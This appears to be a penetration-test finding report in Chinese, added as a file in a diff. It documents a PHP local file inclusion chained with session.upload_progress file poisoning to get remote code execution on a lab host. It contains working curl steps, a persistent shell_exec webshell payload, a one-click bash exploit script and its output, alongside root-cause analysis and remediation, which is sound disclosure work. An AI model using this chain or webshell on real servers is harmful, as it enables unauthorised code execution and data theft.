@@ -1,0 +1,260 @@
+critical	pending	/vuln.php 本地文件包含 + session.upload_progress 会话文件投毒 → 远程代码执行	http://172.30.0.12/vuln.php?page= 对 include 无任何过滤；配合 session.upload_progress.enabled=On、cleanup=Off、save_path=/tmp，可以向 PHP_SESSION_UPLOAD_PROGRESS 值植入 PHP 代码、用指定 PHPSESSID 发 multipart 请求写盘 /tmp/sess_<id>，再经 /vuln.php?page=/tmp/sess_<id> 包含执行。实测在 PHP 8.2.35 上以 www-data (uid=33) 执行任意命令并复现命令回显。	# /vuln.php 本地文件包含 + session.upload_progress 会话文件投毒 → 远程代码执行
+
+## 概述
+
+`http://172.30.0.12/vuln.php` 将用户可控的 GET 参数 `page` 未经过滤直接传给 `include()`，构成任意本地文件包含（LFI）。结合该 PHP 8.2.35 实例上 `session.upload_progress.enabled=On`、`session.upload_progress.cleanup=Off`、`session.save_path=/tmp` 的配置，攻击者在 multipart 请求的 `PHP_SESSION_UPLOAD_PROGRESS` 字段值中植入 PHP 代码，使会话文件 `/tmp/sess_<PHPSESSID>` 落盘并保留；随后通过 `/vuln.php?page=/tmp/sess_<PHPSESSID>` 包含该文件，即以 Apache/PHP 运行用户 `www-data (uid=33)` 执行任意 PHP/系统命令，并可稳定回显。
+
+该利用链**独立于**任务关注的 CVE-2026-109618 / CVE-2026-109619 补丁：即使目标已升级到修补后的 PHP 8.2.35，只要 LFI 与上述 session 配置同时存在，仍可直接取得代码执行。
+
+## 影响与危害
+
+- **严重等级：Critical（严重）**。理由：无需认证、单次 HTTP 请求即可写入可控 PHP 文件并包含执行，实测已获得 `www-data` 任意系统命令执行与回显。
+- 可直接读取容器内任意文件（源码、`php.ini`、`/etc/passwd`、Apache 配置等），通过 `php://filter` 还可 Base64 泄露源码——实测已读出 `/var/www/html/vuln.php`、`index.php`、`app/.user.ini`、`api/.user.ini` 等。
+- 以应用身份读写文件、窥探同机进程与环境，并可在容器/主机内横向（`disable_functions` 为空、`open_basedir` 为空，无任何 PHP 层限制）。
+- 会话文件持久化（`cleanup=Off`）意味着投毒后可长期复用同一 webshell，隐蔽性高。
+- 该 RCE 链使得攻击者不再需要利用 PHP 内核漏洞（CVE-2026-109618/109619）即可达成任务目标“代码执行”，等同于修补了 PHP 但仍存在完整的远程代码执行面。
+
+## 受影响范围
+
+- **资产/URL**：`http://172.30.0.12/vuln.php`（可被任意用户访问，无需认证）。
+- **可控参数**：`GET page`（直接进入 `include()`）。
+- **触发配置**（实测）：
+  - `session.upload_progress.enabled = On`（会话文件投毒入口）
+  - `session.upload_progress.cleanup = Off`（投毒会话文件持久保留）
+  - `session.save_path = /tmp`（可预测/可控路径 `/tmp/sess_<PHPSESSID>`）
+  - `session.save_handler = files`、`session.serialize_handler = php`、`file_uploads = On`、`upload_tmp_dir` 为空
+  - `allow_url_include = 0`、`allow_url_fopen = 1`、`open_basedir` 空、`disable_functions` 空、`display_errors = On`、`memory_limit = 32M`、`post_max_size = 256M`、`max_file_uploads = 100000`
+- **PHP/平台**：PHP 8.2.35（Apache mod_php / apache2handler，Apache/2.4.72），容器主机 `e0d16330d9be`（Linux 6.12.68-linuxkit aarch64），Web 用户 `www-data (uid=33)`。
+- **同目录关联**：`/var/www/html/index.php`（`session_start()`，用于触发 upload_progress 写会话）、`nosession.php`、`app/upload.php`、`api/endpoint.php` 均存在但未发现进一步入口；`app/.user.ini` 将 `session.serialize_handler` 设为 `php_serialize`，`api/.user.ini` 设为 `php`（与本链无直接关系，但提示后续可关注会话反序列化面）。
+
+## 复现步骤
+
+> 前置：目标可访问；配置如“受影响范围”所列。
+
+1. **确认 LFI 与版本信息**
+   ```bash
+   curl -s 'http://172.30.0.12/index.php'
+   # → PHP 8.2.35 / SAPI apache2handler / upload_progress 1 / OK
+   curl -s 'http://172.30.0.12/vuln.php?page=php://filter/convert.base64-encode/resource=/var/www/html/vuln.php' | base64 -d
+   # → <?php $page = $_GET['page'] ?? 'home'; include($page);
+   ```
+
+2. **准备一个可上传的普通文件**（任意小文件，用于让 multipart 会话落盘）
+   ```bash
+   echo 'AAAAAAAAAA' > x.txt
+   ```
+
+3. **通过 `session.upload_progress` 投毒会话文件**（Cookie 指定 PHPSESSID，`PHP_SESSION_UPLOAD_PROGRESS` 字段值即要写入并执行的 PHP 代码）
+   ```bash
+   SID=poc2026
+   PAYLOAD='<?php system("id; echo PWNED_BY_SESSION_LFI"); ?>'
+   curl -s -o /dev/null -w 'upload %{http_code}\n' \
+     -b "PHPSESSID=$SID" \
+     --form-string "PHP_SESSION_UPLOAD_PROGRESS=$PAYLOAD" \
+     -F 'f=@x.txt;type=text/plain' \
+     'http://172.30.0.12/index.php'
+   ```
+
+4. **包含已落盘的会话文件触发代码执行**
+   ```bash
+   curl -s "http://172.30.0.12/vuln.php?page=/tmp/sess_$SID"
+   # → upload_progress_uid=33(www-data) gid=33(www-data) groups=33(www-data)
+   #   PWNED_BY_SESSION_LFI
+   #   |a:5:{s:10:"start_time";i:1797579869;...s:4:"done";b:1;...}
+   ```
+
+5. **（可选）构造可复用 webshell 变体**（会话文件落盘后长期有效，由 `c` 参数接收命令）
+   ```bash
+   PAYLOAD='<?php echo "PWN_START:"; echo shell_exec($_GET["c"]); echo ":PWN_END"; ?>'
+   curl -s -b 'PHPSESSID=pwn12345' \
+     --form-string "PHP_SESSION_UPLOAD_PROGRESS=$PAYLOAD" \
+     -F 'f=@x.txt;type=text/plain' 'http://172.30.0.12/index.php'
+   curl -s --get 'http://172.30.0.12/vuln.php' \
+     --data-urlencode 'page=/tmp/sess_pwn12345' --data-urlencode 'c=id'
+   # → PWN_START:uid=33(www-data) gid=33(www-data) groups=33(www-data):PWN_END
+   ```
+
+## 证据
+
+> 本漏洞记录未绑定抓包流量（get_finding_traffic 返回 bindings=[]，version=0）；以下为探索节点 #37 与事实节点 #38 中保存的实际命令输出。
+
+**1) 漏洞源码（经 `php://filter/convert.base64-encode` 读取）**
+
+```php
+=== /var/www/html/vuln.php ===
+<?php
+$page = $_GET['page'] ?? 'home';
+include($page);
+
+=== /var/www/html/index.php ===
+<?php
+session_start();
+echo "PHP " . PHP_VERSION . "\n";
+echo "SAPI " . php_sapi_name() . "\n";
+echo "upload_progress " . ini_get('session.upload_progress.enabled') . "\n";
+echo "OK\n";
+```
+
+**2) 关键 php.ini 配置（经 LFI 读取 `/usr/local/etc/php/php.ini` 及 `php -i`）**
+
+```
+memory_limit = 32M
+post_max_size = 256M
+upload_max_filesize = 256M
+max_input_vars = 100000
+max_file_uploads = 100000
+display_errors = On
+error_reporting = E_ALL
+session.upload_progress.enabled = On
+session.upload_progress.cleanup = Off
+session.save_path = /tmp
+```
+
+```
+file_uploads => On => On
+upload_tmp_dir => no value => no value
+session.save_handler => files => files
+session.save_path => /tmp => /tmp
+session.serialize_handler => php => php
+session.upload_progress.cleanup => Off => Off
+session.upload_progress.enabled => On => On
+session.upload_progress.freq => 1% => 1%
+session.upload_progress.min_freq => 1 => 1
+session.upload_progress.name => PHP_SESSION_UPLOAD_PROGRESS => PHP_SESSION_UPLOAD_PROGRESS
+session.upload_progress.prefix => upload_progress_ => upload_progress_
+```
+
+**3) `poc2026` 投毒 + 包含执行的原始回显**
+
+```
+upload 200
+upload_progress_uid=33(www-data) gid=33(www-data) groups=33(www-data)
+PWNED_BY_SESSION_LFI
+|a:5:{s:10:"start_time";i:1797579869;s:14:"content_length";i:356;s:15:"bytes_processed";i:356;s:4:"done";b:1;s:5:"files";a:1:{i:0;a:7:{s:10:"field_name";s:1:"f";s:4:"name";s:5:"x.txt";s:8:"tmp_name";s:14:"/tmp/php78NjLW";s:5:"error";i:0;s:4:"done";b:1;s:10:"start_time";i:1797579869;s:15:"bytes_processed";i:11;}}}
+```
+
+**4) 持久化 webshell 变体（`/tmp/sess_pwn12345`，`c` 参数任意命令回显）**
+
+```
+upload_progress_PWN_START:uid=33(www-data) gid=33(www-data) groups=33(www-data)
+e0d16330d9be
+Linux e0d16330d9be 6.12.68-linuxkit #1 SMP Mon Feb  2 10:12:50 UTC 2026 aarch64 GNU/Linux
+---
+total 16
+drwxr-xr-x 7 www-data www-data  224 Dec 18 07:29 .
+drwxr-xr-x 3 root     root     4096 Nov  5 07:20 ..
+drwxr-xr-x 4 www-data www-data  128 Dec 16 03:11 api
+drwxr-xr-x 4 www-data www-data  128 Dec 16 03:11 app
+-rw-r--r-- 1 www-data www-data  186 Dec 16 03:11 index.php
+-rw-r--r-- 1 www-data www-data   58 Dec 16 03:11 nosession.php
+-rw-r--r-- 1 www-data www-data   55 Dec 16 03:11 vuln.php
+:PWN_END|a:5:{s:10:"start_time";i:1797579844;...}
+```
+
+**5) 会话文件属性与 PHP 执行环境（经 webshell 的 `php` CLI 读取）**
+
+```
+-rw------- 1 www-data www-data 403 Dec 18 07:44 /tmp/sess_pwn12345
+---
+/tmp/sess_pwn12345 403 600 www-data
+---
+0|1|||32M|256M|100000
+```
+（`0|1|||32M|256M|100000` 依次为 `allow_url_include=0 | allow_url_fopen=1 | open_basedir=空 | disable_functions=空 | memory_limit=32M | post_max_size=256M | max_file_uploads=100000`）
+
+```
+upload_progress_PWN_START:PHP 8.2.35 (cli) (built: Nov  5 2026 07:30:24) (NTS)
+Copyright (c) The PHP Group
+/usr/local/bin/php
+:PWN_END
+```
+
+**6) 备选路径排除（补充）**
+
+- `/proc/self/environ` 经 include 返回 `Permission denied`（`include(/proc/31/environ)`）。
+- `/var/log/apache2/access.log` / `error.log` 经 include 报 `No such file or directory`——实际为指向 `/dev/stdout`、`/dev/stderr` 的符号链接，故 Log poisoning 在本容器不可行。
+- `/api/` 目录浏览 403；`/var/www/html/app/upload.php`、`api/endpoint.php` 内容仅为 `PHP 8.2.35\nno session_start` 桩代码。
+
+## PoC
+
+一键复现脚本（bash，依赖 `curl`）：
+
+```bash
+#!/usr/bin/env bash
+# 用法: ./poc_lfi_session_rce.sh [TARGET_BASE] [SID]
+# 例:   ./poc_lfi_session_rce.sh http://172.30.0.12 poc2026
+set -euo pipefail
+BASE="${1:-http://172.30.0.12}"
+SID="${2:-poc2026}"
+WORK="$(mktemp -d)"
+trap 'rm -rf "$WORK"' EXIT
+
+# 1) 上传用占位文件（任意内容）
+printf 'AAAAAAAAAA' > "$WORK/x.txt"
+
+# 2) 投毒会话文件：GET c 参数即任意命令
+PAYLOAD='<?php echo "PWN_START:"; echo shell_exec($_GET["c"]); echo ":PWN_END"; ?>'
+curl -s -o /dev/null -w "[*] upload_progress POST -> HTTP %{http_code}\n" \
+  -b "PHPSESSID=$SID" \
+  --form-string "PHP_SESSION_UPLOAD_PROGRESS=$PAYLOAD" \
+  -F "f=@$WORK/x.txt;type=text/plain" \
+  "$BASE/index.php"
+
+# 3) 通过 LFI 包含投毒后的会话文件并执行命令
+echo "[*] executing: id"
+curl -s --get "$BASE/vuln.php" \
+  --data-urlencode "page=/tmp/sess_$SID" \
+  --data-urlencode 'c=id'
+echo
+
+# 4) 复用同一会话文件执行更多命令
+echo "[*] executing: hostname; uname -a"
+curl -s --get "$BASE/vuln.php" \
+  --data-urlencode "page=/tmp/sess_$SID" \
+  --data-urlencode 'c=hostname; uname -a'
+echo
+```
+
+要点说明：
+- `PHPSESSID` 为任意合法会话 ID（实测 `poc2026`、`pwn12345` 均被接受）。
+- 无需先访问生成会话：`PHP_SESSION_UPLOAD_PROGRESS` 字段值会在 multipart 处理阶段直接写入 `/tmp/sess_<PHPSESSID>`；因 `cleanup=Off`，请求结束后文件保留，可长期复用。
+- session 文件内容形如 `upload_progress_<?php ...?>|a:5:{...}`，前置的 `upload_progress_` 文本原样输出，PHP 标签正常执行，尾部序列化数据为普通文本输出，不影响执行。
+
+## 根因分析
+
+1. **不安全的文件包含（CWE-98/CWE-22）**：`vuln.php` 中 `$page = $_GET['page'] ?? 'home'; include($page);` 对 `page` 无白名单、无路径规范化、无前缀校验，导致任意本地路径（乃至 `php://filter` 等封装器）均可被包含。
+2. **危险的 PHP 会话上传进度配置（CWE-94 入口）**：`session.upload_progress.enabled=On` 允许客户端字段 `PHP_SESSION_UPLOAD_PROGRESS` 的内容原样写入会话文件；`session.upload_progress.cleanup=Off` 使该文件不被清除；`session.save_path=/tmp` 且 `session.save_handler=files` 让文件名可预测（`sess_<PHPSESSID>`）且与包含源位于同一命名空间。三者叠加即构成“可写且可包含”的文件。
+3. **缺少纵深防御**：`open_basedir` 为空、`disable_functions` 为空、`display_errors=On`（回显错误便于探测）、Web 运行用户为通用的 `www-data`，使 LFI 直接升级为无限制命令执行。
+4. **暴露面提示**：`index.php` 主动调用 `session_start()`，且页面回显 `upload_progress 1`，向攻击者直接确认了 session.upload_progress 链可用。
+5. **与 CVE-2026-109618/109619 的关系**：该 RCE **不依赖** PHP 内核 OOM longjmp / stale global state 缺陷；PHP 8.2.35 的补丁只修复了那两个 CVE，并不能阻断此 LFI 链。因此“已修补 8.2.35”并不能说明目标无可代码执行面。
+
+## 修复建议
+
+1. **立即消除 LFI（根治）**：
+   - 彻底禁止将用户输入直接传入 `include/require`。改为固定映射表，例如：
+     ```php
+     $pages = ['home' => __DIR__.'/pages/home.php', 'about' => __DIR__.'/pages/about.php'];
+     $key = $_GET['page'] ?? 'home';
+     if (!array_key_exists($key, $pages)) { http_response_code(404); exit; }
+     include $pages[$key];
+     ```
+   - 若必须按路径包含，则先做 `realpath()`，并用前缀白名单（`str_starts_with($real, '/var/www/html/pages/')`）+ 禁止 `..`/空字节/封装器，拒绝 `php://`、`data:`、`/tmp` 等路径。
+   - 保持 `allow_url_include=Off`（当前为 0），并在 `php.ini` 增加 `open_basedir=/var/www/html:/tmp` 尽量缩小可读范围（更好的做法是仅 `/var/www/html`）。
+2. **收紧 session.upload_progress 配置**（若业务不使用上传进度，直接关闭）：
+   - `session.upload_progress.enabled = Off`；若必须使用，则 `session.upload_progress.cleanup = On`（并接受残余竞态，仍不能替代 LFI 修复）。
+   - 将 `session.save_path` 从共享 `/tmp` 改为专用的、非 Web 可包含路径之外且权限受限的目录（如 `/var/lib/php/sessions`，属主 `www-data`、`0700`），并避免使用可被攻击者控制的会话 ID 直接命名落盘场景。
+3. **加固 PHP 执行面**：
+   - 生产环境 `display_errors = Off`、`expose_php = Off`、`error_reporting` 仅写日志。
+   - `disable_functions` 禁用 `system,shell_exec,passthru,exec,proc_open,popen,pcntl_exec` 等（仅作纵深防御，不可替代 LFI 修复）。
+   - Web 运行用户使用最小权限专用账户（非 root、非可读敏感目录）。
+4. **清理与审计**：
+   - 立即清理 `/tmp/sess_*`（尤其 403B 的 `/tmp/sess_poc2026`、`/tmp/sess_pwn12345`）及任何含 PHP 标签的会话文件；重启/清理共享 `/tmp`。
+   - 审计 Web 访问日志中 `vuln.php` 的 `page=` 是否出现 `/tmp/sess_`、`php://`、`/proc/`、`..` 等特征；检查是否存在其他 `include` 型代码。
+   - 对同机其他目录（`app/`、`api/`）的 `.user.ini` 差异（`session.serialize_handler` 在 `app/` 为 `php_serialize`、`api/` 为 `php`）做安全复核，确认无会话反序列化相关弱点。
+5. **长期**：引入 SAST/代码审计规则（PHP 危险函数 sink: `include`、`require`、`eval` 等对 `$_GET/$_POST/$_REQUEST` 的数据流）、上线 WAF 对 `page=` 的路径穿越与封装器做拦截，并在 CI 中对 `php.ini` 的 session/upload 配置做基线校验。
+
+## 备注（证据完整性与边界）
+
+- 本漏洞记录未绑定 HTTP 抓包（`get_finding_traffic` 返回 `bindings: []`，version=0），上述内容均来自探索节点 #37、事实节点 #38 及 work#2/intent 36 的实际命令执行回显，未做额外推测。
+- 任务最初目标为“验证 CVE-2026-109618/109619 在 PHP 8.2.35 上是否仍可代码执行”——依据 work#1/intent 31、33 的结论，这两个 CVE 的利用路径在 8.2.35 上未打通（无绕过证据）；本报告确认的代码执行来自独立的 LFI+session.upload_progress 链，应与 CVE 验证结论分别对待。
+
